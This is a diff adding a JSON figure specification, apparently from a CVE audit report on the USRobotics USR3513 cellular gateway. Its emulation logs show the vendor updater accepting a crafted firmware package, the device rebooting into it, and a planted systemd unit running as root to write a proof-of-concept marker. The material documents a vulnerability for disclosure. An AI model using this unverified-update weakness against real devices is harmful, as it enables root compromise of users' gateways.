@@ -1,0 +1,26 @@
+{
+ "output": "/home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/USRobotics/USR3513_Courier_4G_LTE_Cat_1_Cellular_Gateway_FW_0153_Intel___B15-07/image/5_emulation.png",
+ "lang": "text",
+ "start_line": 1,
+ "hl_lines": [
+  [
+   5,
+   8
+  ],
+  [
+   9,
+   11
+  ],
+  [
+   18,
+   20
+  ],
+  25,
+  [
+   31,
+   36
+  ]
+ ],
+ "title": "Full-system QEMU, USR3513 FW 0153 - vendor updater installs the crafted package, device reboots, planted unit executes",
+ "code": "# (a) guest serial console, stage 1 (B1507-LAB lines = lab observer mirroring the vendor files to kmsg)\n[   36.901162] systemd[1]: Reached target Multi-User System.\n[   50.262856] B1507-LAB: lighttpd listens on 192.168.10.250:80 after 16 s\n[  154.805755] systemd[1]: Stopping System Logging Service...\n[  156.614820] B1507-LAB: lte57xfw.zip=30334976 fwlog: \n[  158.649544] B1507-LAB: lte57xfw.zip=62614158 fwlog: \n[  159.678411] systemd[1]: Stopped Lightspeed serial to IP..\n[  160.702556] B1507-LAB: lte57xfw.zip=62614158 fwlog: [Mon Dec 28 16:56:34 GMT 2026] Remove /media/realroot/tmp_fw/image-lspeed-quark.ext3\n[  887.124313] B1507-LAB: lte57xfw.zip=62614158 fwlog: [Mon Dec 28 17:08:40 GMT 2026] repaired /medial/realroot\n[  889.414326] systemd-shutdown[1]: Rebooting.\n[  889.419597] reboot: Restarting system\n\n# (b) /media/realroot/upgradefw.log - log of the vendor writefw.sh, read back from the emulated SD card\n[Mon Dec 28 16:56:33 GMT 2026] Start upgrade firmware\nArchive:  /var/volatile/lte57xfw.zip\n  inflating: image-lspeed-quark.ext3\nExtracted all file to /media/realroot/tmp_fw\nExtracted all file to /media/realroot/tmp_fw\n[Mon Dec 28 16:57:44 GMT 2026] Remove /media/realroot/image-lspeed-quark.ext3\n[Mon Dec 28 16:59:33 GMT 2026] Upgraded image-lspeed-quark.ext3\n# grub.conf after 'sed default 3 -> 2' (writefw.sh:93):\ndefault 2\n\n# (c) host, after the reboot: sha256 of the boot files read from the SD card (7z x -so <sd.img> <file> | sha256sum)\n/media/realroot/image-lspeed-quark.ext3                314572800  76e1949fd2ed2106f76b63582a9cdc69c19753b0f71f74014d35eaf878ec393a\n#      crafted image inside poc_fw.zip  = 76e1949fd2ed2106f76b63582a9cdc69c19753b0f71f74014d35eaf878ec393a\n#      vendor image in USR3513-0153 zip = d1108d97e64276098f1354e35637b286c515993088a6efee212432a21b57a8c0\n/media/realroot/bzImage                                  2350048  5cc5db54f7e2de6417159ed645bf3720965775ef5f0da08168f0a21e5b2a39f9\n\n# (d) stage 2 - first boot of the updated card: the unit planted in the crafted rootfs runs as root\n[   25.491274] systemd[1]: Starting B15-07 PoC marker - unit planted through the unverified firmware update...\n[   30.647305] systemd[1]: Started B15-07 PoC marker - unit planted through the unverified firmware update.\n[   36.199539] systemd[1]: Reached target Multi-User System.\n[  174.420341] Result=success ExecMainStatus=0 Id=b1507-poc-marker.service ActiveState=active SubState=exited \n$ cat /media/realroot/POC_MARKER.txt   (written by b1507-poc-marker.service, uid 0)\nB15-07 POC MARKER: attacker-supplied firmware booted on Mon Dec 28 17:09:55 UTC 2026\n"
+}
